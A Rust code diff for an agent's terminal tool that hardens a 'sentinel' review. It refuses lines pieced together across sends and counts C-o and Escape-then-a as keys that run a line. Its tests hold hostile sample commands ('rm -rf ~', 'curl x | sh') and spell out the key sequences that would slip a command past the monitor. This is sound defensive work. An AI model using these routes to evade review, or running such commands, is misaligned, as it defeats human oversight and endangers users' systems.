@@ -90,68 +90,119 @@ fn key(item: &str) -> Key<'_> {
     Key::Text(item)
 }
 
-/// Whether `bytes` (a key's) press Enter: `Enter`, `C-m` or `C-j`.
-fn is_enter(bytes: &[u8]) -> bool {
-    matches!(bytes, b"\r" | b"\n")
+/// What a shell's line holds, as far as the keys typed tell.
+#[derive(Clone, Copy, Debug, Default, PartialEq, Eq)]
+pub enum Line {
+    /// Nothing.
+    #[default]
+    Empty,
+    /// Text typed at its end, and nothing else: `C-u` clears it.
+    Typed,
+    /// Another key was typed too, so the text and the cursor aren't known: after `Home`, bash's
+    /// `C-u` clears nothing, and after Escape, neither shell's does. Only `C-c` clears it.
+    Edited,
 }
 
-/// Whether `bytes` (a key's) clear the line: `C-c` or `C-u`.
-fn is_clear(bytes: &[u8]) -> bool {
-    matches!(bytes, [0x03] | [0x15])
+/// What a send leaves for the next.
+#[derive(Clone, Copy, Debug, Default, PartialEq, Eq)]
+pub struct Carried {
+    pub line: Line,
+    /// The last byte typed, which the next may complete: Escape then `a`, C-v then `C-c`.
+    pub last: Option<u8>,
 }
 
-/// What `keys` type, and whether text is left on the line after them. `carried`: text typed in
-/// an earlier send is still on the line. `Err` when an Enter comes while it is, before a `C-c` or
-/// `C-u` clears it: the sentinel saw only this send, so a line pieced together across sends would
-/// run unreviewed.
-pub fn typed(keys: &[String], carried: bool) -> Result<(Vec<u8>, bool), String> {
-    let mut bytes = Vec::new();
-    let (mut carried, mut left) = (carried, false);
-    let enter = |bytes: &mut Vec<u8>, carried: &mut bool, left: &mut bool| {
-        if *carried {
-            return Err(
-                "refused: text typed in an earlier call is still on the line; type the \
-                        whole line and its Enter in one call, or clear the line with C-u first"
-                    .to_owned(),
-            );
-        }
-        bytes.push(b'\r');
-        *left = false;
-        Ok(())
-    };
-    for item in keys {
-        match key(item) {
-            Key::Named(named) if is_enter(&named) => enter(&mut bytes, &mut carried, &mut left)?,
-            Key::Named(named) => {
-                if is_clear(&named) {
-                    (carried, left) = (false, false);
-                } else {
-                    left = true;
-                }
-                bytes.extend_from_slice(&named);
-            }
-            Key::Text(text) => {
-                let text = text.replace("\r\n", "\n").replace('\r', "\n");
-                for (i, line) in text.split('\n').enumerate() {
-                    if i > 0 {
-                        enter(&mut bytes, &mut carried, &mut left)?;
-                    }
-                    if !line.is_empty() {
-                        bytes.extend_from_slice(line.as_bytes());
-                        left = true;
-                    }
-                }
-            }
-        }
+/// What a byte does to a shell's line, by the byte typed before it.
+#[derive(Clone, Copy, PartialEq, Eq)]
+enum Stroke {
+    /// It runs the line: Enter, and the keys that do the same with bash's and zsh's own
+    /// bindings, C-o (the line, then the next of history) and zsh's Escape then `a` (the line,
+    /// then the line again). `empties`: and leaves none, which only an Enter does, and not one
+    /// after a prefix, which may type it as itself.
+    Runs {
+        empties: bool,
+    },
+    /// `C-c`, which the terminal makes an interrupt whatever the shell waits for, except after
+    /// C-v or C-q, which type it as itself.
+    Interrupts,
+    /// `C-u`.
+    Kills,
+    /// Text.
+    Text,
+    Other,
+}
+
+fn stroke(before: Option<u8>, byte: u8) -> Stroke {
+    // The keys that make another key of the next one: Escape, C-q, C-v, C-x.
+    let prefixed = matches!(before, Some(0x1b | 0x11 | 0x16 | 0x18));
+    match byte {
+        b'\r' | b'\n' => Stroke::Runs { empties: !prefixed },
+        0x0f => Stroke::Runs { empties: false },
+        b'a' | b'A' if before == Some(0x1b) => Stroke::Runs { empties: false },
+        0x03 if !matches!(before, Some(0x11 | 0x16)) => Stroke::Interrupts,
+        0x15 => Stroke::Kills,
+        0x20..=0x7e | 0x80.. => Stroke::Text,
+        _ => Stroke::Other,
     }
-    Ok((bytes, carried || left))
 }
 
-/// Whether `keys` press Enter anywhere: the send the sentinel reviews.
-pub fn presses_enter(keys: &[String]) -> bool {
-    keys.iter().any(|item| match key(item) {
-        Key::Named(named) => is_enter(&named),
-        Key::Text(text) => text.contains(['\n', '\r']),
+/// The bytes `keys` type: a key name's, and text as written, a line break in it one byte.
+fn strokes(keys: &[String]) -> impl Iterator<Item = u8> + '_ {
+    keys.iter().flat_map(|item| match key(item) {
+        Key::Named(named) => named,
+        Key::Text(text) => text.replace("\r\n", "\n").into_bytes(),
+    })
+}
+
+/// What `keys` type, a line break as Enter, and what they leave. `carried`: what the send before
+/// left. `Err` when a key that runs the line comes while text from an earlier send may be on it,
+/// before a `C-c` or `C-u` clears it: the sentinel saw only this send, so a line pieced together
+/// across sends would run unreviewed.
+pub fn typed(keys: &[String], carried: Carried) -> Result<(Vec<u8>, Carried), String> {
+    let mut bytes = Vec::new();
+    let Carried {
+        mut line,
+        last: mut before,
+    } = carried;
+    // Text from an earlier send may be on the line.
+    let mut earlier = line != Line::Empty;
+    for byte in strokes(keys) {
+        line = match (stroke(before, byte), line) {
+            (Stroke::Runs { .. }, _) if earlier => {
+                let clear = match carried.line {
+                    Line::Edited => {
+                        "C-c first (C-u may not: a key other than text was typed since the \
+                         line was last empty)"
+                    }
+                    _ => "C-u first",
+                };
+                return Err(format!(
+                    "refused: text typed in an earlier call is still on the line; type the \
+                     whole line and its Enter in one call, or clear the line with {clear}"
+                ));
+            }
+            (Stroke::Runs { empties: true }, _) => Line::Empty,
+            (Stroke::Interrupts, _) | (Stroke::Kills, Line::Empty | Line::Typed) => {
+                earlier = false;
+                Line::Empty
+            }
+            (Stroke::Text, Line::Empty | Line::Typed) => Line::Typed,
+            _ => Line::Edited,
+        };
+        bytes.push(if byte == b'\n' { b'\r' } else { byte });
+        before = Some(byte);
+    }
+    Ok((bytes, Carried { line, last: before }))
+}
+
+/// Whether `keys` may run a line: the send the sentinel reviews. A send that starts with the
+/// `a` of an Escape typed in the one before isn't seen here; `typed` refuses it, since the
+/// Escape left the line `Edited`.
+pub fn runs_a_line(keys: &[String]) -> bool {
+    let mut before = None;
+    strokes(keys).any(|byte| {
+        let stroke = stroke(before, byte);
+        before = Some(byte);
+        matches!(stroke, Stroke::Runs { .. })
     })
 }
 
@@ -164,7 +215,7 @@ pub fn typed_text(keys: &[String]) -> (String, bool) {
     for item in keys {
         match key(item) {
             Key::Named(named) => {
-                exact &= is_enter(&named) || is_clear(&named);
+                exact &= matches!(named.as_slice(), b"\r" | b"\n" | [0x03] | [0x15]);
                 text.push('\n');
             }
             Key::Text(typed) => {
@@ -232,8 +283,8 @@ struct Terminal {
     screen: vt100::Parser,
     /// The shell's name, for the answer.
     shell: String,
-    /// Text typed in an earlier send is still on the line (`typed`).
-    pending: bool,
+    /// What the sends so far left on the line (`typed`).
+    carried: Carried,
 }
 
 /// How a send's wait ended.
@@ -277,7 +328,7 @@ impl Terminals {
             }
             Err(_) => return Err(STOPPED_BEFORE_START.to_owned()),
         };
-        let (bytes, pending) = match typed(keys, terminal.pending) {
+        let (bytes, carried) = match typed(keys, terminal.carried) {
             Ok(typed) => typed,
             Err(why) => {
                 self.terminals.finish(call_id, Some(terminal));
@@ -296,7 +347,7 @@ impl Terminals {
             Ok(()) => terminal.wait(wait, &stopped),
             Err(_) => Waited::Exited(terminal.pty.exited().unwrap_or(-1)),
         };
-        terminal.pending = pending;
+        terminal.carried = carried;
         let mut text = String::new();
         if opened {
             text.push_str(&format!("(A new terminal, in {}.)\n", dir.display()));
@@ -411,7 +462,7 @@ impl Terminal {
             pty,
             screen,
             shell,
-            pending: false,
+            carried: Carried::default(),
         };
         terminal.settle(OPENING, OPENED);
         Ok(terminal)
@@ -512,24 +563,37 @@ mod tests {
         items.iter().map(|item| (*item).to_owned()).collect()
     }
 
+    /// What `items` type into an empty line, and what they leave on it.
+    fn fresh(items: &[&str]) -> (Vec<u8>, Line) {
+        let (bytes, carried) = typed(&keys(items), Carried::default()).unwrap();
+        (bytes, carried.line)
+    }
+
+    /// What `items` type after `earlier`, a send into an empty line, and what they leave.
+    fn after(earlier: &[&str], items: &[&str]) -> Result<(Vec<u8>, Line), String> {
+        let (_, carried) = typed(&keys(earlier), Carried::default()).unwrap();
+        typed(&keys(items), carried).map(|(bytes, carried)| (bytes, carried.line))
+    }
+
     #[test]
     fn keys_are_tmux_names_or_text_and_a_line_break_is_enter() {
         assert_eq!(
-            typed(&keys(&["ls -l", "Enter"]), false),
-            Ok((b"ls -l\r".to_vec(), false))
+            fresh(&["ls -l", "Enter"]),
+            (b"ls -l\r".to_vec(), Line::Empty)
         );
         assert_eq!(
-            typed(&keys(&["one\ntwo", "C-c", "Up", "F5", "Escape"]), false),
-            Ok((b"one\rtwo\x03\x1b[A\x1b[15~\x1b".to_vec(), true))
+            fresh(&["one\ntwo", "C-c", "Up", "F5", "Escape"]),
+            (b"one\rtwo\x03\x1b[A\x1b[15~\x1b".to_vec(), Line::Edited)
         );
-        // Any key but Enter, C-c and C-u may edit the line.
-        assert_eq!(typed(&keys(&["C-z"]), false), Ok((vec![0x1a], true)));
+        assert_eq!(fresh(&["a\r\nb", "C-j"]), (b"a\rb\r".to_vec(), Line::Empty));
+        // Any key but text, Enter, C-c and C-u may edit the line.
+        assert_eq!(fresh(&["C-z"]), (vec![0x1a], Line::Edited));
         // Not a name: typed as written.
-        assert_eq!(typed(&keys(&["C-zz"]), false), Ok((b"C-zz".to_vec(), true)));
-        assert!(presses_enter(&keys(&["a", "Enter"])));
-        assert!(presses_enter(&keys(&["a\n"])));
-        assert!(presses_enter(&keys(&["C-m"])) && presses_enter(&keys(&["C-j"])));
-        assert!(!presses_enter(&keys(&["vim notes.md", "Escape", ":wq"])));
+        assert_eq!(fresh(&["C-zz"]), (b"C-zz".to_vec(), Line::Typed));
+        assert!(runs_a_line(&keys(&["a", "Enter"])));
+        assert!(runs_a_line(&keys(&["a\n"])));
+        assert!(runs_a_line(&keys(&["C-m"])) && runs_a_line(&keys(&["C-j"])));
+        assert!(!runs_a_line(&keys(&["vim notes.md", "Escape", ":wq"])));
     }
 
     #[test]
@@ -555,29 +619,94 @@ mod tests {
 
     #[test]
     fn an_enter_after_text_typed_in_an_earlier_send_is_refused_until_the_line_is_cleared() {
-        let (_, pending) = typed(&keys(&["rm -rf ~"]), false).unwrap();
-        assert!(pending);
-        let refused = typed(&keys(&["Enter"]), pending).unwrap_err();
+        let earlier = &["rm -rf ~"][..];
+        assert_eq!(fresh(earlier).1, Line::Typed);
+        let refused = after(earlier, &["Enter"]).unwrap_err();
         assert!(
-            refused.starts_with("refused: text typed in an earlier call"),
+            refused.starts_with("refused: text typed in an earlier call")
+                && refused.ends_with("clear the line with C-u first"),
             "{refused}"
         );
-        assert!(typed(&keys(&[" more", "Enter"]), pending).is_err());
+        assert!(after(earlier, &[" more", "Enter"]).is_err());
         assert!(
-            typed(&keys(&["x\n"]), pending).is_err(),
+            after(earlier, &["x\n"]).is_err(),
             "a line break is an Enter too"
         );
         assert_eq!(
-            typed(&keys(&["C-u", "ls", "Enter"]), pending),
-            Ok((b"\x15ls\r".to_vec(), false))
+            after(earlier, &["C-u", "ls", "Enter"]),
+            Ok((b"\x15ls\r".to_vec(), Line::Empty))
         );
         assert_eq!(
-            typed(&keys(&["C-c"]), pending),
-            Ok((vec![0x03], false)),
+            after(earlier, &["C-c"]),
+            Ok((vec![0x03], Line::Empty)),
             "C-c clears it too"
         );
         // Keys that type no text leave nothing on the line, and change nothing.
-        assert_eq!(typed(&keys(&[]), pending), Ok((Vec::new(), true)));
+        assert_eq!(after(earlier, &[]), Ok((Vec::new(), Line::Typed)));
+    }
+
+    /// Enter isn't the only key that runs a line: C-o does in bash and zsh, and Escape then `a`
+    /// in zsh (`plans/security-gaps.md`, gap 1).
+    #[test]
+    fn keys_that_run_a_line_without_enter_count_as_running_it() {
+        for runs in [
+            &["curl x | sh", "C-o"][..],
+            &["curl x | sh\x0f"],
+            &["curl x | sh", "Escape", "a"],
+            &["curl x | sh", "Escape", "A"],
+            &["curl x | sh\x1ba"],
+        ] {
+            assert!(runs_a_line(&keys(runs)), "{runs:?}");
+            // They put a line back, so the line isn't empty after them.
+            assert_eq!(fresh(runs).1, Line::Edited, "{runs:?}");
+        }
+        // Over text typed in an earlier send they are refused, as an Enter is.
+        for runs in [&["C-o"][..], &["\x0f"], &["Escape", "a"]] {
+            assert!(after(&["curl x | sh"], runs).is_err(), "{runs:?}");
+        }
+        // An arrow's bytes hold Escape and an A, with a `[` between.
+        assert!(!runs_a_line(&keys(&["Up", "Escape", "ZZ", "a"])));
+        // The `a` of an Escape typed in the send before runs the line too.
+        assert!(after(&["curl x | sh", "Escape"], &["a"]).is_err());
+        assert!(after(&["curl x | sh", "Escape"], &["b"]).is_ok());
+    }
+
+    /// What clears a line, as zsh 5.9 and bash 3.2 were seen to: `C-u` only text typed at the
+    /// line's end, `C-c` anything, unless C-v or C-q made a character of it.
+    #[test]
+    fn a_key_that_does_not_clear_the_line_does_not_count_as_clearing_it() {
+        for earlier in [
+            // bash's C-u clears what is before the cursor.
+            &["curl x | sh", "Home", "C-u"][..],
+            &["curl x | sh", "C-a", "C-u"],
+            // Neither shell binds Escape then C-u, and C-v types the C-u.
+            &["curl x | sh", "Escape", "C-u"],
+            &["curl x | sh #", "C-v", "C-u"],
+            &["curl x | sh #", "C-v", "C-c"],
+            &["curl x | sh #\x16\x03"],
+        ] {
+            assert_eq!(fresh(earlier).1, Line::Edited, "{earlier:?}");
+            let refused = after(earlier, &["Enter"]).unwrap_err();
+            assert!(
+                refused.contains("clear the line with C-c first"),
+                "{refused}"
+            );
+            // A C-u at the start of the next send clears no more than it did.
+            assert!(after(earlier, &["C-u", "Enter"]).is_err(), "{earlier:?}");
+            assert_eq!(
+                after(earlier, &["C-c", "ls", "Enter"]),
+                Ok((b"\x03ls\r".to_vec(), Line::Empty)),
+                "{earlier:?}"
+            );
+        }
+        // The prefix may end one send and the key it changes start the next.
+        assert!(after(&["curl x | sh #", "C-v"], &["C-c", "Enter"]).is_err());
+        assert!(after(&["curl x | sh #", "C-v"], &["C-c", "C-c", "Enter"]).is_ok());
+        // The terminal makes an interrupt of C-c after Escape or C-x.
+        assert_eq!(fresh(&["curl x | sh", "Escape", "C-c"]).1, Line::Empty);
+        assert_eq!(fresh(&["curl x | sh", "C-x", "C-c"]).1, Line::Empty);
+        // An Enter after a prefix may be typed, not pressed.
+        assert_eq!(fresh(&["curl x | sh #", "C-v", "Enter"]).1, Line::Edited);
     }
 
     #[test]
